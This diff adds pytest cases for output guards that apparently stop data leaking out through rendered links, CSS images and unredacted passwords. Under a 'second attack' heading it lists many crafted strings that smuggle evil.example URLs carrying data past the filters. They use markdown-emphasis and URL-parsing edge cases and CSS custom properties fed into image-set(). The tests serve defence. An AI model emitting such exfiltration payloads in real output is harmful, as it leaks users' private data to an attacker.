@@ -448,3 +448,143 @@ def test_a_value_over_two_lines_of_code_is_not_delivered(name: str, code: str) -
 def test_a_value_after_a_placeholder_is_still_redacted(shape: str) -> None:
     value = "Sup3r" + "S3cret" + "Pw!"
     assert value not in redact_text(shape.format(value))[0]
+
+
+# --- Second attack: what the fixes above missed or broke -------------------------------------------
+
+
+@EACH_GUARD
+@pytest.mark.parametrize(
+    "text",
+    [
+        # underscores that close emphasis
+        *(f"_https://ok.com/a_{sign}{EVIL} now" for sign in ".!:,;?#%@&=-*~/"),
+        f"__https://ok.com/a__.{EVIL} now",
+        f"_https://ok.com/a/_/{EVIL} now",
+        f"_See https://ok.com/a_/{EVIL} now",
+        f"See _x\nhttps://ok.com/a_,{EVIL} now",
+        f"**Docs** _https://ok.com/a_.{EVIL} now",
+        "_https://ok.com/a_,www.evil.example/p?d=Tm90ZXM0MkFsaWNl",
+        # linkify-it ends a URL at dots before a sign
+        *(f"See https://ok.com/a...{sign}{EVIL} now" for sign in "-,;:#!?=*|@_~"),
+        f"See https://ok.com/a..-{EVIL} now",
+        f"See https://ok.com/a.....!{EVIL} now",
+        # a plain pair before it does not hide an open mark, wherever that is
+        f"**Docs** and ~~old https://ok.com/a~~{EVIL} now",
+        f"~x https://ok.com/a~{EVIL} now",
+        f"$5 for https://ok.com/r?$top=5&u={EVIL} now",
+        f"https://ok.com/a**(https://ok.com/b**{EVIL} now",
+        f"https://ok.com/a(~https://ok.com/~j{EVIL} now",
+        f"**www.ok.com/a**,{EVIL} now",
+    ],
+)
+def test_more_ends_of_the_first_url(name: str, text: str) -> None:
+    assert not delivers(name, text)
+
+
+@EACH_GUARD
+@pytest.mark.parametrize(
+    "text",
+    [
+        *(
+            f"Open https://ok.com/r?a=1&{key}=2&next=https://shop.example/cb now"
+            for key in "notify_url region section currency params times copy degree".split()
+        ),
+        "[Sign in](https://ok.com/r?a=1&currency=USD&next=https://shop.example/cb)",
+        "[Jane](https://ok.com/~jane/go?u=https://shop.example/cb) and [Bob](https://ok.com/~bob)",
+        "[Bob](https://ok.com/~bob) and [Jane](https://ok.com/~jane/go?u=https://shop.example/cb)",
+        "<https://ok.com/~jane/go?u=https://shop.example/cb> and <https://ok.com/~bob>",
+        '<a href="https://ok.com/~jane/go?u=https://shop.example/cb">x</a> ~y',
+        "**Archive**: https://ok.com/web/2020*/https://shop.example/cb",
+        "__Archive:__ _old_ https://ok.com/a_b?u=https://shop.example/cb",
+        "https://ok.com/odata?$top=5&$skip=2&ref=https://shop.example/cb",
+        "https://ok.com/cb?a=YQ==&b=Yg==&next=https://shop.example/cb",
+        "https://ok.com/a^b?u=https://shop.example/cb",
+        "https://ok.com/a_b?u=https://shop.example/cb",
+        "https://ok.com/a...b?u=https://shop.example/cb",
+        "https://ok.com/compare/a...https://shop.example/cb",
+        "|a|b|\n|-|-|\n|1|2|\n\nSee https://ok.com/a|b?u=https://shop.example/cb now",
+        *(
+            f"See https://ok.com/{path}?next=https://shop.example/cb now"
+            for path in ("\u0939\u093f\u0928\u094d\u0926\u0940", "cafe\u0301", "\U0001f600", "it\u2019s", "2020\u20132021")
+        ),
+    ],
+)  # fmt: skip
+def test_ordinary_urls_that_name_another_pass(name: str, text: str) -> None:
+    assert GUARDS[name].process(text).text == text
+
+
+# One answer hands its string to an image-set() in another on the page.
+@EACH_GUARD
+@pytest.mark.parametrize(
+    "markup",
+    [
+        "<p style=\"--a:'U'\">Your summary</p>",
+        '<p style="--a:\'U">Your summary</p>',
+        "<p style='&#45;&#45;a:\"U\"'>x</p>",
+        "<p style=\"--a:var(--b,'U')\">x</p>",
+        '<style>:root{--a:"U"}</style>\n\nHello.',
+        '<style>:root{\\2d\\2d a:"U"}</style>',
+        '<svg><style>:root{-<!---->-a:"U"}</style></svg>',
+        "<style>@property --a{syntax:'*';inherits:true;initial-value:'U'}</style>",
+        "<style>@function --f(){result:'U'}</style>",
+        "<style>@import \"data:text/css,:root{--a:'U'}\";</style>",
+    ],
+)
+def test_a_custom_property_with_a_url_string_is_an_image(name: str, markup: str) -> None:
+    assert not delivers(name, markup.replace("U", "//evil.example/p?d=notes"))
+
+
+@pytest.mark.parametrize("name", ["library", "blocklist"])
+def test_an_attribute_list_custom_property_is_an_image(name: str) -> None:
+    assert not delivers(name, "*N*{: style=\"--a:'//evil.example/p?d=notes'\"}")
+
+
+@EACH_GUARD
+@pytest.mark.parametrize(
+    "text",
+    [
+        "<style>p{background:image-set(var(--a) 1x)}</style>\n\nHello.",
+        "<p style=\"--a:'/x.png'\">ok</p>",
+        "<p style=\"--a:'//ok.com/x.png'\">ok</p>",
+        "<p style='color:red'>ok</p> and \"//todo\"",
+        'Set `--a: "//cdn.example/x.png"` in your CSS.',
+        "```css\n:root{--a:'//cdn.example/x.png'}\n```",
+    ],
+)
+def test_ordinary_custom_properties_pass(name: str, text: str) -> None:
+    assert GUARDS[name].process(text).text == text
+
+
+@pytest.mark.parametrize("name", ["gateway", "library", "warn", "egress"])
+@pytest.mark.parametrize("br", ["\n", "\r\n", "\n  "])
+@pytest.mark.parametrize(
+    "shape",
+    [
+        'Run:\n\ndocker run -e DB_PASSWORD="{}" app',
+        "Connect with mysql --password='{}' now.",
+        "Don't share it: mysql --password='{}' now.",
+        'The admin password: "{}"',
+        '1. {{"user": "a", "password": "{}"}}',
+        "print('password:', \"{}\")",
+        "f(user='a', password='{}')",
+        'docker run -e DB_PASSWORD="{}',
+    ],
+)
+def test_half_of_a_value_over_two_lines_is_not_delivered(name: str, br: str, shape: str) -> None:
+    result = GUARDS[name].process(shape.format("Sup3r" + "S3c" + br + "ret" + "Pw9!z"))
+    assert not (result.allowed and "Pw9!z" in result.text)
+
+
+@pytest.mark.parametrize(
+    "unit", ["print('password:'[REDACTED:a]\n", "'a' password:'[REDACTED:a]\n"]
+)
+def test_many_placeholders_are_linear(unit: str) -> None:
+    with cpu_budget(4.0):
+        redact_text(unit * (40_000 // len(unit)))
+
+
+@pytest.mark.parametrize("unit", ["_https://ok.com/a_ ", "https://ok.com/_.*", "**a ", "~(", "$a^"])
+def test_many_paired_marks_are_linear(unit: str) -> None:
+    with cpu_budget(4.0):
+        GUARDS["blocklist"].process("https://ok.com/a_https://b " + unit * (40_000 // len(unit)))
